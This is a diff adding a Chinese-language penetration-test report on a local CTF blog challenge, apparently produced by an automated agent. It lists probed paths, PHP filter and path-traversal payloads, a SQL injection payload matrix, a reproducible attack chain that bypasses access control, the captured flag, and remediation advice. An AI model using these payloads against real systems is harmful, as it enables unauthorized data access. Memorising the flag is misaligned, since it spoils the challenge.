@@ -1,0 +1,304 @@
+# 渗透测试执行报告
+
+## 1. 概述
+
+### 1.1 测试目标
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32771/ |
+| 测试任务 | 查找属于 Secret 分类的帖子内容并提取 flag |
+| 执行时间 | 2026-12-04 10:40 - 11:03 |
+| 执行环境 | Apache/2.4.54 (Debian) + PHP/7.4.33 |
+| 测试性质 | CTF 挑战环境，受控测试 |
+
+### 1.2 执行计划
+
+采用分层递进式渗透测试方法论，按优先级排列以下攻击向量：
+
+| 优先级 | 方向 | 对应假设 | 结果 |
+|--------|------|----------|------|
+| P0 | 首页 HTML 源码分析与 JS 资源提取 | H1: 存在 JS/API 端点 | 证伪 |
+| P1 | 部署暴露与源码线索挖掘 | H5: 源码/配置泄露 | 证伪 |
+| P1 | PHP 伪协议源码读取 | LFI/文件包含 | 证伪 |
+| P0 | SQL 注入与过滤绕过 | H2/H3: 参数篡改/IDOR | **命中** |
+| P2 | 隐藏路径与认证态探测 | H4: 认证绕过 | 证伪 |
+| P3 | 浏览器执行与客户端存储 | 前端缓存泄露 | 无新发现 |
+
+### 1.3 最终结果
+
+**Flag 已获取：**
+
+```
+flag{7b228415-018a-4446-ad84-66153396e7c6}
+```
+
+---
+
+## 2. 环境指纹
+
+通过首页响应头与 HTML 源码确认目标环境特征：
+
+- **Web 服务器**: Apache/2.4.54 (Debian)
+- **后端语言**: PHP/7.4.33
+- **架构**: 纯服务端渲染 (SSR)，无前端 JavaScript 框架，无 SPA 路由，无 API 端点
+- **功能**: 博客应用，通过 `GET /?category=<value>` 参数实现分类过滤
+- **分类选项**: All, Nature, Tech, Cooking, Photography, Health, Secret
+- **源码路径泄露**: PHP Notice 暴露 `/var/www/html/index.php` 第 28 行，变量 `$category` 未正确初始化
+
+---
+
+## 3. 子任务执行详情
+
+### 3.1 子任务 1-1：首页 HTML 源码分析与 JS 资源提取
+
+**目标**: 获取完整响应体，分析是否存在 JS 文件引用或 API 端点。
+
+**执行工具**: `do_http_request` (2 次调用)
+
+**关键发现**:
+
+1. 响应体为纯 HTML，包含一个 `<form>` 表单用于分类过滤，无任何 `<script>` 标签引用外部 JS 文件。
+2. 唯一 JS 为下拉菜单的 `onchange="this.form.submit()"` 事件处理器。
+3. 无 `data-*` 属性、无 `href`/`action` 指向非静态资源的路径。
+4. `?category=Secret` 返回与无参数请求完全相同的 5630 字节响应体，显示 Nature/Tech/Cooking/Photography/Health 帖子，不包含任何 Secret 帖子。
+5. PHP Notice 泄露源码路径 `/var/www/html/index.php` 第 28 行。
+
+**结论**: H1 假设证伪。应用为传统 PHP SSR，无 API 表面，后续转向服务端逻辑分析。
+
+---
+
+### 3.2 子任务 1-2：部署暴露与源码线索挖掘
+
+**目标**: 探测 18 个标准部署暴露路径。
+
+**执行工具**: `batch_do_http_request` (1 次调用，18 个路径并发)
+
+**探测路径与结果**:
+
+| 路径 | 状态码 | 处置 |
+|------|--------|------|
+| /.git/config | 404 | 排除 |
+| /.git/HEAD | 404 | 排除 |
+| /.env | 404 | 排除 |
+| /robots.txt | 404 | 排除 |
+| /sitemap.xml | 404 | 排除 |
+| /debug | 404 | 排除 |
+| /api-docs | 404 | 排除 |
+| /swagger.json | 404 | 排除 |
+| /swagger-ui.html | 404 | 排除 |
+| /openapi.json | 404 | 排除 |
+| /backup | 404 | 排除 |
+| /backup.zip | 404 | 排除 |
+| /.DS_Store | 404 | 排除 |
+| /phpinfo.php | 404 | 排除 |
+| /server-status | 403 | mod_status 安装但受限 |
+| /actuator/health | 404 | 排除 |
+| /metrics | 404 | 排除 |
+| /console | 404 | 排除 |
+
+**结论**: H5 假设证伪。应用部署干净，无版本控制、无备份文件、无调试端点暴露。
+
+---
+
+### 3.3 子任务 1-3：PHP 伪协议源码读取
+
+**目标**: 利用已泄露的源码路径 `/var/www/html/index.php`，通过 PHP 伪协议尝试读取源码。
+
+**执行工具**: `batch_do_http_request` (1 次调用，5 种 payload)
+
+**Payload 与响应**:
+
+| # | Payload | 状态码 | 响应大小 | 响应内容 |
+|---|---------|--------|----------|----------|
+| 1 | `category=php://filter/convert.base64-encode/resource=index` | 200 | 1515B | "No posts found." |
+| 2 | `category=php://filter/read=convert.base64-encode/resource=/var/www/html/index` | 200 | 1515B | "No posts found." |
+| 3 | `category=php://filter/convert.base64-encode/resource=index.php` | 200 | 1515B | "No posts found." |
+| 4 | `page=php://filter/convert.base64-encode/resource=index` | 200 | 5630B | 正常页面（page 参数被忽略） |
+| 5 | `category=../../etc/passwd` | 200 | 1515B | "No posts found." |
+
+**关键行为差异分析**:
+
+- `?category=Secret` 或空值 → 返回 5630B（全部公开帖子）
+- `?category=<无效值>` → 返回 1515B（"No posts found."）
+- PHP 伪协议和路径遍历均被当作"无效 category 值"处理
+
+**结论**: category 参数不用于 `include`/`require`，仅用于数据过滤。LFI/文件包含向量不存在。行为差异揭示服务端存在分类过滤逻辑，SQL 注入为最可能的攻击路径。
+
+---
+
+### 3.4 子任务 1-4：基于源码的 SQL 注入与过滤绕过（关键突破）
+
+**目标**: 对 `category` 参数执行 SQL 注入全梯度测试。
+
+**执行工具**: `batch_do_http_request` (1 次调用，10 种 payload) + `do_http_request` (1 次，获取完整响应) + `cybersecurity-risk` (1 次，落档)
+
+**SQL 注入 Payload 测试矩阵**:
+
+| # | Payload | 状态码 | 响应大小 | 结果 |
+|---|---------|--------|----------|------|
+| 1 | `category=Nature` | 200 | 2771B | 基线对照：仅 3 篇 Nature 帖子 |
+| 2 | `category=Nature' OR '1'='1` | 200 | **6352B** | **命中**：返回全部帖子含 Secret |
+| 3 | `category=' OR 1=1-- -` | 200 | **6352B** | **命中**：同上 |
+| 4 | `category=' OR 1=1-- ` | 200 | **6352B** | **命中**：同上 |
+| 5 | `category=' UNION SELECT 1,2,3-- -` | 200 | 1547B | 报错：列数不匹配 |
+| 6 | `category=' UNION SELECT 1,2,3,4-- -` | 200 | 1547B | 报错：列数不匹配 |
+| 7 | `category=' UNION SELECT 1,2,3,4,5-- -` | 200 | 1547B | 报错：列数不匹配 |
+| 8 | `category=' AND 1=0 UNION SELECT title,content,category,id FROM posts WHERE category='Secret'-- -` | 200 | 1547B | 报错：列数不匹配 |
+| 9 | `category=Secret'-- -` | 200 | 1515B | "No posts found." |
+| 10 | `category=%2553ecret` | 200 | 1515B | "No posts found." |
+
+**成功 Payload 完整响应证据** (`do_http_request` 获取完整 6352B):
+
+```
+GET /?category=Nature' OR '1'='1 HTTP/1.1
+Host: 127.0.0.1:32771
+```
+
+响应体末尾包含 Secret 帖子：
+
+```html
+<div class='post'>
+    <h2>SECRET POST</h2>
+    <p>Category: Secret</p>
+    <img src='images/' alt='SECRET POST' style='width:200px;height:200px;'/>
+    <p><FLAG>flag{7b228415-018a-4446-ad84-66153396e7c6}</FLAG>...</p>
+</div>
+```
+
+**漏洞分析**:
+
+- **漏洞类型**: SQL Injection (CWE-89) → Access Control Bypass
+- **触发参数**: `category` (GET)
+- **有效 Payload**: `Nature' OR '1'='1`
+- **利用原理**: `category` 参数值直接拼接进入 MySQL SELECT 语句的 WHERE 子句，未使用参数化查询或输入转义。注入 `OR '1'='1` 使 WHERE 条件恒真，返回数据库中所有帖子（包含 Secret 分类），绕过服务端对 Secret 帖子的访问控制过滤。
+- **UNION SELECT 测试**: 3/4/5 列均报 "The used SELECT statements have a different number of columns"，确认原始查询列数不在 3-5 范围内（可能为 2 列或 6 列以上）。
+- **负向对照**: `?category=Nature` 仅返回 2771B（3 篇 Nature 帖子）；`?category=Secret` 返回 5630B（全部公开帖子但无 Secret），证明 Secret 帖子正常状态下不可见。
+
+**响应文件**: `/home/djx/yakit-projects/temp/http-response-3093316551.txt`
+
+**风险落档**: 已通过 `cybersecurity-risk` 工具记录，severity=high，type=sqli。
+
+---
+
+### 3.5 子任务 1-5：隐藏路径与认证态探测
+
+**目标**: 探测认证端点与源码备份文件。
+
+**执行工具**: `batch_do_http_request` (1 次调用，11 个路径)
+
+**探测结果**:
+
+| 路径 | 状态码 |
+|------|--------|
+| /login | 404 |
+| /register | 404 |
+| /admin | 404 |
+| /api/posts | 404 |
+| /posts | 404 |
+| /data | 404 |
+| /database | 404 |
+| /source | 404 |
+| /index.php.bak | 404 |
+| /index.php.swp | 404 |
+| /.index.php.swp | 404 |
+
+**结论**: H4 假设证伪。应用无认证体系，无 Set-Cookie 响应头，无 Session/Token 机制。Secret 分类的访问控制完全依赖服务端 SQL 查询逻辑。
+
+---
+
+### 3.6 子任务 1-6：浏览器真实执行与客户端存储探测
+
+**目标**: 兜底路径，检查前端是否存在隐藏的 Secret 数据缓存。
+
+**执行工具**: `use_browser` (2 次调用：open + eval JS)
+
+**探测维度与结果**:
+
+| 维度 | 结果 |
+|------|------|
+| localStorage | 空 |
+| sessionStorage | 空 |
+| IndexedDB | 可用但无数据 |
+| 隐藏元素 (display:none/visibility:hidden) | 无 |
+| HTML 注释 | 无 |
+| Secret 相关选择器 | 无 |
+| Network XHR/Fetch 请求 | 无（仅 12 个静态资源请求） |
+
+**结论**: 浏览器执行路径无新增攻击面，与 SSR 判定一致。
+
+---
+
+## 4. 可复现攻击链
+
+### Step 1: 基线确认（正常分类过滤）
+
+```
+GET /?category=Nature HTTP/1.1
+Host: 127.0.0.1:32771
+```
+
+→ 200, 2771 bytes，仅返回 3 篇 Nature 帖子
+
+### Step 2: Secret 不可见确认
+
+```
+GET /?category=Secret HTTP/1.1
+Host: 127.0.0.1:32771
+```
+
+→ 200, 5630 bytes，返回全部公开帖子但无 Secret 帖子
+
+### Step 3: SQL 注入绕过访问控制
+
+```
+GET /?category=Nature%27%20OR%20%271%27%3D%271 HTTP/1.1
+Host: 127.0.0.1:32771
+```
+
+→ 200, **6352 bytes**，返回数据库全部帖子含 SECRET POST
+
+### Step 4: Flag 提取
+
+从响应体定位：
+
+```html
+<p><FLAG>flag{7b228415-018a-4446-ad84-66153396e7c6}</FLAG>...</p>
+```
+
+---
+
+## 5. 假设验证总结
+
+| 假设 | 内容 | 结果 | 证伪/证实依据 |
+|------|------|------|---------------|
+| H1 | 存在 JS/API 端点 | 证伪 | 首页无 `<script>` 标签，Network 仅含静态资源 |
+| H2 | 分类查询接口存在参数篡改绕过 | **证实** | `category=Nature' OR '1'='1` 返回全部帖子 |
+| H3 | IDOR 遍历可触达 Secret 帖子 | 未触发 | SQL 注入已直达，无需 ID 遍历 |
+| H4 | 存在认证/权限体系 | 证伪 | /login、/register 均 404，无 Set-Cookie |
+| H5 | 部署暴露源码/配置 | 证伪 | 18 个探测路径全部 404/403 |
+| - | PHP 伪协议 LFI | 证伪 | category 用于数据过滤非文件包含 |
+
+---
+
+## 6. 结论
+
+本次渗透测试通过系统性多路径探测，在确认目标为纯 SSR PHP 应用后，基于分类参数产生的响应差异（5630B vs 1515B）推断后端存在 SQL 查询逻辑，最终通过 SQL 注入 `category` 参数使 WHERE 条件恒真，成功绕过 Secret 分类的服务端访问控制过滤，获取目标 flag。
+
+**已确认漏洞**: SQL Injection in `category` GET parameter (CWE-89)，严重度 High。
+
+**修复建议**:
+1. 使用参数化查询（Prepared Statements / PDO 绑定参数）替代字符串拼接构造 SQL
+2. 对 `category` 参数实施白名单校验，仅允许预定义分类值
+3. 生产环境关闭 PHP Notice/Error 显示，避免路径与逻辑泄露
+
+---
+
+## 7. 参考文件
+
+| 文件路径 | 内容 |
+|----------|------|
+| `/home/djx/yakit-projects/temp/http-response-3093316551.txt` | SQL 注入成功完整响应（6352B，含 Flag） |
+| `/home/djx/yakit-projects/temp/batch-http-results-1531005086.txt` | 10 种 SQL 注入 payload 批量测试结果 |
+| `/home/djx/yakit-projects/temp/batch-http-results-2678244706.txt` | 11 个隐藏路径探测结果 |
+| `/home/djx/yakit-projects/aispace/4093_session_20261204_0fca9/directly_answer_20261204_11_02_58.md` | 结构化交付摘要 |
